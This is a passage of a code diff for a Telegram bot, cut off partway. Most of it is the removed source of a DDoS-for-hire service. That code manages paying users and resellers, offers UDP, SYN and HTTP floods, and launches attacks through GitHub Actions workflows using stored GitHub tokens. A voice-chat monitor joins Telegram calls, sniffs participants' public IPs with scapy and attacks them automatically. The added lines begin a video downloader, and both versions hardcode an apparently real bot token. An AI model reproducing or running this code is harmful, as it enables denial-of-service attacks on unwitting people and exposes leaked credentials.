@@ -1,3415 +1,2213 @@
-import os
-import sqlite3
-import logging
-import threading
-import time
-import random
-import string
-import csv
-import shutil
-import schedule
-import asyncio
-from datetime import datetime, timedelta
-from telegram import Update, KeyboardButton, ReplyKeyboardMarkup, InlineKeyboardButton, InlineKeyboardMarkup
-from telegram.ext import Application, CommandHandler, ContextTypes, MessageHandler, filters, CallbackQueryHandler
-from github import Github, GithubException
-from telethon import TelegramClient, events
-from telethon.tl.functions.channels import GetFullChannelRequest, JoinChannelRequest
-from telethon.tl.functions.phone import GetGroupCallRequest, JoinGroupCallRequest, LeaveGroupCallRequest
-from scapy.all import sniff, UDP, IP
+"""
+╔══════════════════════════════════════════════════════════════╗
+║   VIDEO DOWNLOADER BOT  v3  —  YouTube · TikTok · Instagram  ║
+║   Facebook · X/Twitter · Reddit · Pinterest · Vimeo · more   ║
+╚══════════════════════════════════════════════════════════════╝
+RUN:  python main.py
 
-logging.basicConfig(
-    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
-    level=logging.INFO
-)
-logger = logging.getLogger(__name__)
+সব সেটিং এই ফাইলের ভিতরেই বসানো যায় (নিচে CONFIG অংশ) — .env লাগবেই না।
+চাইলে .env / host Variables দিয়েও দেওয়া যায় (সেগুলো কোডের মানের সাথে যোগ হয়)।
 
-BOT_TOKEN = "9078479426:AAFVes54xsH2n9nUpoMJY65_6Kzdza8yGs4"
-YML_FILE_PATH = ".github/workflows/main.yml"
-BINARY_FILE_NAME = "neo"
-BINARY_STORAGE_PATH = "stored_binary.bin"
-ADMIN_IDS = [6753121703, 8906782967]
-DB_PATH = "bot_database.db"
+Optional env: BOT_TOKEN, OWNER_ID / OWNER_ID2 / OWNER_IDS (comma separated), DEV_CONTACT, DATA_DIR,
+              COOKIES_FILE, PROXY_URL, COBALT_API_URL, COBALT_API_KEY, LOCAL_BOT_API,
+              MAX_UPLOAD_MB, MAX_PARALLEL, AUTO_UPDATE_YTDLP (1/0)
+"""
+import asyncio, csv, html, importlib, importlib.util, io, logging, os, re, secrets, shutil, sqlite3
+import subprocess, sys, tempfile, time
+from urllib.parse import urlparse, parse_qs, urlencode, urlunparse
 
-TELEGRAM_API_ID = 12345678
-TELEGRAM_API_HASH = "your_api_hash_here"
-TELEGRAM_PHONE = "+1234567890"
+# ============================================================================
+#                              ★  CONFIG  ★
+#   এখানে সরাসরি বসিয়ে দিন — আলাদা .env বা Variables না দিলেও চলবে।
+# ============================================================================
+BOT_TOKEN_INLINE = "9078479426:AAFVes54xsH2n9nUpoMJY65_6Kzdza8yGs4"                 # যেমন: "123456:ABC-DEF..."
+OWNER_IDS_INLINE = [6753121703,8639874063]                 # যেমন: [123456789, 987654321]   ← মালিকদের Telegram numeric ID
+DEV_CONTACT_INLINE = "@Rafsanvai0"
+PROXY_INLINE = ""                     # optional, যেমন "http://user:pass@host:port" (YouTube/IG datacenter-IP block এড়াতে)
+COBALT_API_INLINE = ""                # optional fallback downloader (self-hosted cobalt API url)
+COBALT_KEY_INLINE = ""
+IG_API_INLINE = ""                    # আপনার PHP Instagram API-র লিংক, যেমন "https://yourdomain.com/reel.php"
+IG_API_KEY_INLINE = ""                # PHP ফাইলের API_KEY যদি সেট করা থাকে (না থাকলে খালি রাখুন)
+# ============================================================================
 
-temp_data = {}
-current_attacks = {}
-attack_lock = threading.Lock()
-cooldown_until = 0
-COOLDOWN_DURATION = 40
-MAINTENANCE_MODE = False
-MAX_ATTACKS = 40
-MAX_CONCURRENT_ATTACKS = 1
-ATTACK_METHODS = ["VC FLOOD", "BGMI FLOOD", "UDP FLOOD", "TCP FLOOD", "HTTP FLOOD", "SYN FLOOD"]
+try:
+    from dotenv import load_dotenv
+    load_dotenv()
+except Exception:
+    pass
 
-class VoiceChatMonitor:
-    def __init__(self, api_id, api_hash, phone):
-        self.api_id = api_id
-        self.api_hash = api_hash
-        self.phone = phone
-        self.client = None
-        self.captured_ips = []
-        self.is_running = False
-        
-    async def initialize(self):
-        self.client = TelegramClient('voice_monitor_session', self.api_id, self.api_hash)
-        await self.client.start(phone=self.phone)
-        logger.info("VoiceChatMonitor initialized")
-        
-    async def check_live_stream(self, channel_username):
-        try:
-            if not self.client:
-                await self.initialize()
-            
-            channel = await self.client.get_entity(channel_username)
-            full_chat = await self.client(GetFullChannelRequest(channel))
-            
-            if full_chat.full_chat.call:
-                return True, full_chat.full_chat.call
-            return False, None
-        except Exception as e:
-            logger.error(f"Live stream check failed: {e}")
-            return False, None
-    
-    async def join_voice_chat(self, channel_username):
-        try:
-            if not self.client:
-                await self.initialize()
-            
-            channel = await self.client.get_entity(channel_username)
-            await self.client(JoinChannelRequest(channel))
-            
-            full_chat = await self.client(GetFullChannelRequest(channel))
-            if full_chat.full_chat.call:
-                call = full_chat.full_chat.call
-                await self.client(JoinGroupCallRequest(call=call, params=None))
-                logger.info(f"Joined voice chat in {channel_username}")
-                return True, call
-            return False, None
-        except Exception as e:
-            logger.error(f"Join voice chat failed: {e}")
-            return False, None
-    
-    async def leave_voice_chat(self, call):
-        try:
-            if call:
-                await self.client(LeaveGroupCallRequest(call=call))
-                logger.info("Left voice chat")
-        except Exception as e:
-            logger.error(f"Leave voice chat failed: {e}")
-    
-    def capture_udp_traffic(self, duration=10):
-        self.captured_ips = []
-        
-        def packet_handler(packet):
-            if UDP in packet and IP in packet:
-                dest_ip = packet[IP].dst
-                if dest_ip not in self.captured_ips and not dest_ip.startswith(('10.', '172.', '192.168.')):
-                    self.captured_ips.append(dest_ip)
-        
-        try:
-            sniff(filter="udp", prn=packet_handler, timeout=duration, store=False)
-        except Exception as e:
-            logger.error(f"UDP capture failed: {e}")
-        
-        return self.captured_ips[:5]
-    
-    async def monitor_and_attack(self, channel_username, methods, duration):
-        try:
-            is_live, call_info = await self.check_live_stream(channel_username)
-            
-            if is_live:
-                joined, call = await self.join_voice_chat(channel_username)
-                
-                if joined:
-                    await asyncio.sleep(2)
-                    
-                    capture_thread = threading.Thread(
-                        target=self.capture_udp_traffic,
-                        args=(8,)
-                    )
-                    capture_thread.start()
-                    capture_thread.join()
-                    
-                    captured_ips = self.captured_ips
-                    
-                    await self.leave_voice_chat(call)
-                    
-                    if captured_ips:
-                        for ip in captured_ips:
-                            attack_id = f"auto_{channel_username}_{int(time.time())}"
-                            start_attack(attack_id, ip, 0, duration, 0, methods[0])
-                            
-                            tokens = get_all_tokens()
-                            for token in tokens:
-                                token_id = token[0]
-                                token_str = token[1]
-                                repo = token[3]
-                                if update_yml_file(token_str, repo, ip, 0, duration, methods[0]):
-                                    increment_token_usage(token_id)
-                            
-                            try:
-                                from telegram import Bot
-                                bot = Bot(token=BOT_TOKEN)
-                                await bot.send_message(
-                                    chat_id=ADMIN_IDS[0],
-                                    text=f"☠️ **AUTO ATTACK TRIGGERED**\n"
-                                         f"━━━━━━━━━━━━━━━━━━━━\n"
-                                         f"📺 Channel: `{channel_username}`\n"
-                                         f"🌐 IP: `{ip}`\n"
-                                         f"⚡ Methods: {', '.join(methods)}\n"
-                                         f"⏱️ Duration: {duration}s"
-                                )
-                            except:
-                                pass
-                        
-                        return True, captured_ips
-                    return False, []
-            return False, []
-        except Exception as e:
-            logger.error(f"Monitor and attack failed: {e}")
-            return False, []
+DATA_DIR = os.environ.get("DATA_DIR", ".")
+os.makedirs(DATA_DIR, exist_ok=True)
 
-voice_monitor = VoiceChatMonitor(TELEGRAM_API_ID, TELEGRAM_API_HASH, TELEGRAM_PHONE)
 
-def init_database():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS users (
-            user_id INTEGER PRIMARY KEY,
-            username TEXT,
-            role TEXT,
-            expiry TEXT,
-            banned INTEGER DEFAULT 0,
-            ban_reason TEXT,
-            added_by INTEGER,
-            added_date TEXT,
-            custom_attack_limit INTEGER,
-            failed_attacks INTEGER DEFAULT 0,
-            referral_code TEXT UNIQUE,
-            referred_by INTEGER,
-            total_attacks INTEGER DEFAULT 0
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS attacks (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            user_id INTEGER,
-            ip TEXT,
-            port INTEGER,
-            duration INTEGER,
-            method TEXT,
-            start_time REAL,
-            end_time REAL,
-            status TEXT,
-            success_rate REAL,
-            servers_used INTEGER
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS tokens (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            token TEXT,
-            username TEXT,
-            repo TEXT,
-            added_date TEXT,
-            status TEXT,
-            health_score INTEGER DEFAULT 100,
-            total_attacks INTEGER DEFAULT 0,
-            last_used REAL,
-            priority INTEGER DEFAULT 1
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS referrals (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            referrer_id INTEGER,
-            referred_id INTEGER,
-            bonus_days INTEGER,
-            created_at REAL
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS activity_logs (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            user_id INTEGER,
-            action TEXT,
-            details TEXT,
-            timestamp REAL
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS revenue (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            transaction_type TEXT,
-            amount REAL,
-            user_id INTEGER,
-            date TEXT,
-            description TEXT
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS scheduled_attacks (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            user_id INTEGER,
-            ip TEXT,
-            port INTEGER,
-            duration INTEGER,
-            method TEXT,
-            scheduled_time REAL,
-            executed INTEGER DEFAULT 0
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS settings (
-            key TEXT PRIMARY KEY,
-            value TEXT
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS trial_keys (
-            key TEXT PRIMARY KEY,
-            hours INTEGER,
-            expiry REAL,
-            used INTEGER DEFAULT 0,
-            used_by INTEGER,
-            created_at REAL,
-            created_by INTEGER
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS pending_users (
-            user_id INTEGER PRIMARY KEY,
-            username TEXT,
-            request_date TEXT
-        )
-    ''')
-    
-    cursor.execute('''
-        CREATE TABLE IF NOT EXISTS auto_attack_targets (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            user_id INTEGER,
-            channel_username TEXT,
-            methods TEXT,
-            duration INTEGER DEFAULT 120,
-            status INTEGER DEFAULT 1,
-            created_at REAL,
-            last_triggered REAL
-        )
-    ''')
-    
-    conn.commit()
-    conn.close()
-    
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    for admin_id in ADMIN_IDS:
-        cursor.execute('SELECT user_id FROM users WHERE user_id = ?', (admin_id,))
-        if not cursor.fetchone():
-            ref_code = generate_referral_code()
-            cursor.execute('''
-                INSERT INTO users (user_id, username, role, expiry, added_by, added_date, referral_code)
-                VALUES (?, ?, ?, ?, ?, ?, ?)
-            ''', (admin_id, f"owner_{admin_id}", "primary_owner", "LIFETIME", admin_id, 
-                  datetime.now().strftime("%Y-%m-%d %H:%M:%S"), ref_code))
-    conn.commit()
-    conn.close()
-    
-    set_setting('maintenance_mode', '0')
-    set_setting('cooldown_duration', '40')
-    set_setting('max_attacks', '40')
-    set_setting('max_concurrent_attacks', '3')
-    set_setting('auto_ban_threshold', '5')
-    set_setting('welcome_message', 'Welcome to the DDoS Bot! 🚀')
-    set_setting('referral_bonus_days', '3')
-    set_setting('rate_limit_seconds', '5')
-
-def log_activity(user_id, action, details=""):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        INSERT INTO activity_logs (user_id, action, details, timestamp)
-        VALUES (?, ?, ?, ?)
-    ''', (user_id, action, details, time.time()))
-    conn.commit()
-    conn.close()
-
-def add_revenue(transaction_type, amount, user_id, description=""):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        INSERT INTO revenue (transaction_type, amount, user_id, date, description)
-        VALUES (?, ?, ?, ?, ?)
-    ''', (transaction_type, amount, user_id, datetime.now().strftime("%Y-%m-%d"), description))
-    conn.commit()
-    conn.close()
-
-def get_setting(key, default=None):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT value FROM settings WHERE key = ?', (key,))
-    result = cursor.fetchone()
-    conn.close()
-    return result[0] if result else default
-
-def set_setting(key, value):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)', (key, str(value)))
-    conn.commit()
-    conn.close()
-
-def generate_referral_code():
-    while True:
-        code = f"REF-{''.join(random.choices(string.ascii_uppercase + string.digits, k=8))}"
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('SELECT user_id FROM users WHERE referral_code = ?', (code,))
-        if not cursor.fetchone():
-            conn.close()
-            return code
-        conn.close()
-
-def add_auto_target(user_id, channel_username, methods, duration):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        INSERT INTO auto_attack_targets 
-        (user_id, channel_username, methods, duration, created_at, status)
-        VALUES (?, ?, ?, ?, ?, 1)
-    ''', (user_id, channel_username, methods, duration, time.time()))
-    conn.commit()
-    conn.close()
-
-def get_user_auto_targets(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT * FROM auto_attack_targets WHERE user_id = ? AND status = 1', (user_id,))
-    results = cursor.fetchall()
-    conn.close()
-    return results
-
-def disable_auto_target(target_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('UPDATE auto_attack_targets SET status = 0 WHERE id = ?', (target_id,))
-    conn.commit()
-    conn.close()
-
-def disable_all_user_auto_targets(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('UPDATE auto_attack_targets SET status = 0 WHERE user_id = ?', (user_id,))
-    conn.commit()
-    conn.close()
-
-def get_all_active_targets():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT * FROM auto_attack_targets WHERE status = 1')
-    results = cursor.fetchall()
-    conn.close()
-    return results
-
-def monitor_auto_attacks_background():
-    while True:
-        try:
-            targets = get_all_active_targets()
-            for target in targets:
-                target_id, user_id, channel_username, methods, duration, status, created_at, last_triggered = target
-                
-                if last_triggered and (time.time() - last_triggered) < 300:
-                    continue
-                
-                loop = asyncio.new_event_loop()
-                asyncio.set_event_loop(loop)
-                success, captured_ips = loop.run_until_complete(
-                    voice_monitor.monitor_and_attack(channel_username, methods.split(","), duration)
-                )
-                loop.close()
-                
-                if success:
-                    conn = sqlite3.connect(DB_PATH)
-                    cursor = conn.cursor()
-                    cursor.execute(
-                        'UPDATE auto_attack_targets SET last_triggered = ? WHERE id = ?',
-                        (time.time(), target_id)
-                    )
-                    conn.commit()
-                    conn.close()
-        except Exception as e:
-            logger.error(f"Monitor error: {e}")
-        time.sleep(30)
-
-def is_user_banned(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT banned FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result and result[0] == 1
-
-def ban_user(user_id, reason="No reason provided"):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('UPDATE users SET banned = 1, ban_reason = ? WHERE user_id = ?', (reason, user_id))
-    conn.commit()
-    conn.close()
-
-def unban_user(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('UPDATE users SET banned = 0, ban_reason = NULL WHERE user_id = ?', (user_id,))
-    conn.commit()
-    conn.close()
-
-def search_users(query):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        SELECT user_id, username, role, expiry, banned 
-        FROM users 
-        WHERE CAST(user_id AS TEXT) LIKE ? OR username LIKE ?
-        LIMIT 20
-    ''', (f'%{query}%', f'%{query}%'))
-    results = cursor.fetchall()
-    conn.close()
-    return results
-
-def get_user_info(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT * FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result
-
-def is_primary_owner(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT role FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result and result[0] == "primary_owner"
-
-def is_owner(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT role FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result and result[0] in ["primary_owner", "owner", "limited_owner"]
-
-def is_admin(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT role FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result and result[0] == "admin"
-
-def is_reseller(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT role FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result and result[0] == "reseller"
-
-def is_approved_user(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT expiry FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    if result:
-        expiry = result[0]
-        if expiry == "LIFETIME":
-            conn.close()
-            return True
-        try:
-            expiry_time = float(expiry)
-            if time.time() < expiry_time:
-                conn.close()
-                return True
-            else:
-                cursor.execute('DELETE FROM users WHERE user_id = ?', (user_id,))
-                conn.commit()
-        except:
-            pass
-    conn.close()
-    return False
-
-def can_user_attack(user_id):
-    if is_user_banned(user_id):
-        return False
-    maintenance = int(get_setting('maintenance_mode', '0'))
-    if maintenance and not (is_owner(user_id) or is_admin(user_id)):
-        return False
-    return is_owner(user_id) or is_admin(user_id) or is_reseller(user_id) or is_approved_user(user_id)
-
-def get_user_attack_limit(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT custom_attack_limit FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    if result and result[0]:
-        return result[0]
-    return int(get_setting('max_attacks', '40'))
-
-def get_user_attack_count(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT total_attacks FROM users WHERE user_id = ? ', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    return result[0] if result else 0
-
-def increment_failed_attacks(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('UPDATE users SET failed_attacks = failed_attacks + 1 WHERE user_id = ?', (user_id,))
-    cursor.execute('SELECT failed_attacks FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.commit()
-    conn.close()
-    if result:
-        failed_count = result[0]
-        threshold = int(get_setting('auto_ban_threshold', '5'))
-        if failed_count >= threshold:
-            ban_user(user_id, f"Auto-banned: {failed_count} failed attacks")
-            return True
-    return False
-
-def log_attack(user_id, ip, port, duration, method, start_time, end_time, status, success_rate, servers_used):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        INSERT INTO attacks (user_id, ip, port, duration, method, start_time, end_time, status, success_rate, servers_used)
-        VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
-    ''', (user_id, ip, port, duration, method, start_time, end_time, status, success_rate, servers_used))
-    cursor.execute('UPDATE users SET total_attacks = total_attacks + 1 WHERE user_id = ?', (user_id,))
-    conn.commit()
-    conn.close()
-
-def get_user_attack_history(user_id, limit=10):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        SELECT ip, port, duration, method, start_time, status, success_rate
-        FROM attacks
-        WHERE user_id = ?
-        ORDER BY start_time DESC
-        LIMIT ?
-    ''', (user_id, limit))
-    results = cursor.fetchall()
-    conn.close()
-    return results
-
-def get_attack_statistics():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT COUNT(*) FROM attacks')
-    total_attacks = cursor.fetchone()[0]
-    cursor.execute('SELECT COUNT(*) FROM attacks WHERE status = "completed"')
-    successful_attacks = cursor.fetchone()[0]
-    cursor.execute('SELECT AVG(success_rate) FROM attacks WHERE success_rate IS NOT NULL')
-    avg_success_rate = cursor.fetchone()[0] or 0
-    cursor.execute('''
-        SELECT u.username, COUNT(a.id) as attack_count
-        FROM attacks a
-        JOIN users u ON a.user_id = u.user_id
-        GROUP BY a.user_id
-        ORDER BY attack_count DESC
-        LIMIT 5
-    ''')
-    top_users = cursor.fetchall()
-    conn.close()
-    return {
-        'total_attacks': total_attacks,
-        'successful_attacks': successful_attacks,
-        'avg_success_rate': avg_success_rate,
-        'top_users': top_users
-    }
-
-def can_start_attack(user_id):
-    if is_user_banned(user_id):
-        return False, "🚫 **YOU ARE BANNED**\nYour account has been banned."
-    maintenance = int(get_setting('maintenance_mode', '0'))
-    if maintenance and not (is_owner(user_id) or is_admin(user_id)):
-        return False, "⚠️ **MAINTENANCE MODE**\n━━━━━━━━━━━━━━━━━━━━\nBot is under maintenance. Please wait."
-    user_limit = get_user_attack_limit(user_id)
-    user_count = get_user_attack_count(user_id)
-    if user_count >= user_limit:
-        return False, f"⚠️ **MAXIMUM ATTACK LIMIT REACHED**\n━━━━━━━━━━━━━━━━━━━━\nYou have used all {user_limit} attack(s). Contact admin for more."
-    max_concurrent = int(get_setting('max_concurrent_attacks', '3'))
-    if len(current_attacks) >= max_concurrent:
-        return False, f"⚠️ **TOO MANY CONCURRENT ATTACKS**\n━━━━━━━━━━━━━━━━━━━━\nMaximum {max_concurrent} attacks can run simultaneously."
-    return True, "✅ Ready to start attack"
-
-def start_attack(attack_id, ip, port, duration, user_id, method):
-    current_attacks[attack_id] = {
-        "ip": ip,
-        "port": port,
-        "time": duration,
-        "user_id": user_id,
-        "method": method,
-        "start_time": time.time(),
-        "estimated_end_time": time.time() + int(duration)
-    }
-
-def finish_attack(attack_id, success_rate=100, servers_used=0):
-    if attack_id in current_attacks:
-        attack = current_attacks[attack_id]
-        log_attack(
-            attack['user_id'],
-            attack['ip'],
-            attack['port'],
-            attack['time'],
-            attack['method'],
-            attack['start_time'],
-            time.time(),
-            'completed',
-            success_rate,
-            servers_used
-        )
-        del current_attacks[attack_id]
-
-def stop_attack(attack_id):
-    if attack_id in current_attacks:
-        attack = current_attacks[attack_id]
-        log_attack(
-            attack['user_id'],
-            attack['ip'],
-            attack['port'],
-            attack['time'],
-            attack['method'],
-            attack['start_time'],
-            time.time(),
-            'stopped',
-            0,
-            0
-        )
-        del current_attacks[attack_id]
-
-def schedule_attack(user_id, ip, port, duration, method, scheduled_time):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        INSERT INTO scheduled_attacks (user_id, ip, port, duration, method, scheduled_time)
-        VALUES (?, ?, ?, ?, ?, ?)
-    ''', (user_id, ip, port, duration, method, scheduled_time))
-    conn.commit()
-    conn.close()
-
-def add_token_to_db(token, username, repo):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        INSERT INTO tokens (token, username, repo, added_date, status)
-        VALUES (?, ?, ?, ?, ?)
-    ''', (token, username, repo, datetime.now().strftime("%Y-%m-%d %H:%M:%S"), 'active'))
-    conn.commit()
-    conn.close()
-
-def get_all_tokens():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT * FROM tokens WHERE status = "active" ORDER BY priority DESC, health_score DESC')
-    results = cursor.fetchall()
-    conn.close()
-    return results
-
-def update_token_health(token_id, health_score):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('UPDATE tokens SET health_score = ? WHERE id = ?', (health_score, token_id))
-    conn.commit()
-    conn.close()
-
-def increment_token_usage(token_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        UPDATE tokens 
-        SET total_attacks = total_attacks + 1, last_used = ? 
-        WHERE id = ?
-    ''', (time.time(), token_id))
-    conn.commit()
-    conn.close()
-
-def get_token_statistics():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        SELECT username, repo, total_attacks, health_score, priority, last_used
-        FROM tokens
-        WHERE status = "active"
-        ORDER BY total_attacks DESC
-    ''')
-    results = cursor.fetchall()
-    conn.close()
-    return results
-
-def check_token_health():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT id, token, username FROM tokens WHERE status = "active"')
-    tokens = cursor.fetchall()
-    healthy_count = 0
-    unhealthy_count = 0
-    for token_id, token, username in tokens:
-        try:
-            g = Github(token)
-            user = g.get_user()
-            _ = user.login
-            update_token_health(token_id, 100)
-            healthy_count += 1
-        except:
-            update_token_health(token_id, 0)
-            unhealthy_count += 1
-    conn.close()
-    return healthy_count, unhealthy_count
-
-def redeem_referral_code(user_id, referral_code):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id FROM users WHERE referral_code = ?', (referral_code,))
-    referrer = cursor.fetchone()
-    if not referrer:
-        conn.close()
-        return False, "Invalid referral code"
-    referrer_id = referrer[0]
-    if referrer_id == user_id:
-        conn.close()
-        return False, "Cannot use your own referral code"
-    cursor.execute('SELECT referred_by FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    if result and result[0]:
-        conn.close()
-        return False, "You have already used a referral code"
-    bonus_days = int(get_setting('referral_bonus_days', '3'))
-    cursor.execute('SELECT expiry FROM users WHERE user_id = ?', (referrer_id,))
-    expiry_result = cursor.fetchone()
-    if expiry_result:
-        current_expiry = expiry_result[0]
-        if current_expiry != "LIFETIME":
-            try:
-                expiry_timestamp = float(current_expiry)
-                new_expiry = expiry_timestamp + (bonus_days * 24 * 60 * 60)
-                cursor.execute('UPDATE users SET expiry = ? WHERE user_id = ?', (str(new_expiry), referrer_id))
-            except:
-                pass
-    cursor.execute('UPDATE users SET referred_by = ? WHERE user_id = ?', (referrer_id, user_id))
-    cursor.execute('''
-        INSERT INTO referrals (referrer_id, referred_id, bonus_days, created_at)
-        VALUES (?, ?, ?, ?)
-    ''', (referrer_id, user_id, bonus_days, time.time()))
-    conn.commit()
-    conn.close()
-    return True, f"✅ Referral code applied! Referrer gets {bonus_days} bonus days."
-
-def get_referral_stats(user_id):
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT referral_code FROM users WHERE user_id = ?', (user_id,))
-    ref_code = cursor.fetchone()
-    cursor.execute('SELECT COUNT(*) FROM referrals WHERE referrer_id = ?', (user_id,))
-    total_referrals = cursor.fetchone()[0]
-    cursor.execute('SELECT SUM(bonus_days) FROM referrals WHERE referrer_id = ?', (user_id,))
-    bonus_earned = cursor.fetchone()[0] or 0
-    conn.close()
-    return {
-        'referral_code': ref_code[0] if ref_code else None,
-        'total_referrals': total_referrals,
-        'bonus_days_earned': bonus_earned
-    }
-
-def export_users_csv():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id, username, role, expiry, banned FROM users')
-    users = cursor.fetchall()
-    conn.close()
-    filename = f"users_export_{int(time.time())}.csv"
-    with open(filename, 'w', newline='') as f:
-        writer = csv.writer(f)
-        writer.writerow(['UserID', 'Username', 'Role', 'Expiry', 'Banned'])
-        writer.writerows(users)
-    return filename
-
-def import_users_csv(filepath):
-    imported = 0
-    skipped = 0
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    with open(filepath, 'r') as f:
-        reader = csv.DictReader(f)
-        for row in reader:
-            try:
-                user_id = int(row['UserID'])
-                username = row['Username']
-                role = row['Role']
-                expiry = row['Expiry']
-                cursor.execute('SELECT user_id FROM users WHERE user_id = ?', (user_id,))
-                if cursor.fetchone():
-                    skipped += 1
-                    continue
-                ref_code = generate_referral_code()
-                cursor.execute('''
-                    INSERT INTO users (user_id, username, role, expiry, added_date, referral_code)
-                    VALUES (?, ?, ?, ?, ?, ?)
-                ''', (user_id, username, role, expiry, datetime.now().strftime("%Y-%m-%d %H:%M:%S"), ref_code))
-                imported += 1
-            except Exception as e:
-                logger.error(f"Error importing user: {e}")
-                skipped += 1
-    conn.commit()
-    conn.close()
-    return imported, skipped
-
-def backup_database():
-    backup_filename = f"backup_{int(time.time())}.db"
-    shutil.copy2(DB_PATH, backup_filename)
-    return backup_filename
-
-def restore_database(backup_path):
-    shutil.copy2(backup_path, DB_PATH)
-
-def cleanup_old_data():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cutoff_time = time.time() - (30 * 24 * 60 * 60)
-    cursor.execute('DELETE FROM attacks WHERE start_time < ?', (cutoff_time,))
-    cursor.execute('DELETE FROM activity_logs WHERE timestamp < ?', (cutoff_time,))
-    deleted = cursor.rowcount
-    conn.commit()
